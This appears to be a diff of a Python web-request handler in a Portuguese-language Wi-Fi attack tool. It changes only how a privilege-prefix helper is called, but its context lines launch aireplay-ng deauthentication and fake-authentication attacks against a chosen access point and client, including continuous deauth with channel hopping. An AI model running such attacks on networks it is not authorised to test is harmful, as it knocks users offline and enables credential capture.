@@ -4329,7 +4329,7 @@ class Handler(BaseHTTPRequestHandler):
             if canal == "hop":
                 # 🔄 CHANNEL HOPPING - tentar todos os canais
                 import threading
-                priv = self._prefixo_priv()
+                priv = self.app.cap._prefixo_priv()
                 proc = subprocess.Popen(
                     priv + ["aireplay-ng", "--deauth", "0", "-a", bssid, "-c", mac, iface_monitor],
                     stdout=subprocess.PIPE, stderr=subprocess.PIPE
@@ -4364,7 +4364,7 @@ class Handler(BaseHTTPRequestHandler):
                 # Canal fixo
                 subprocess.run(["iwconfig", iface_monitor, "channel", canal], capture_output=True, timeout=5)
                 time.sleep(0.5)
-                priv = self._prefixo_priv()
+                priv = self.app.cap._prefixo_priv()
                 cmd = priv + ["aireplay-ng", "--deauth", "100", "-a", bssid, "-c", mac, iface_monitor]
                 self.app.log.debug(f"Executando: {' '.join(cmd)}", extra=L("ATAQUE"))
                 proc = subprocess.run(cmd, capture_output=True, text=True, timeout=20)
@@ -4440,7 +4440,7 @@ class Handler(BaseHTTPRequestHandler):
             if canal == "hop":
                 # 🔄 CHANNEL HOPPING - tentar todos os canais (1-13)
                 import threading
-                priv = self._prefixo_priv()
+                priv = self.app.cap._prefixo_priv()
                 proc = subprocess.Popen(
                     priv + ["aireplay-ng", "--fakeauth", "0", "-a", bssid, "-h", source_mac, iface_monitor],
                     stdout=subprocess.PIPE, stderr=subprocess.PIPE
@@ -4475,7 +4475,7 @@ class Handler(BaseHTTPRequestHandler):
                 # Canal fixo
                 subprocess.run(["iwconfig", iface_monitor, "channel", canal], capture_output=True, timeout=5)
                 time.sleep(0.5)
-                priv = self._prefixo_priv()
+                priv = self.app.cap._prefixo_priv()
                 cmd = priv + ["aireplay-ng", "--fakeauth", "30", "-a", bssid, "-h", source_mac, iface_monitor]
                 self.app.log.debug(f"Executando: {' '.join(cmd)}", extra=L("ATAQUE"))
                 proc = subprocess.run(cmd, capture_output=True, text=True, timeout=15)
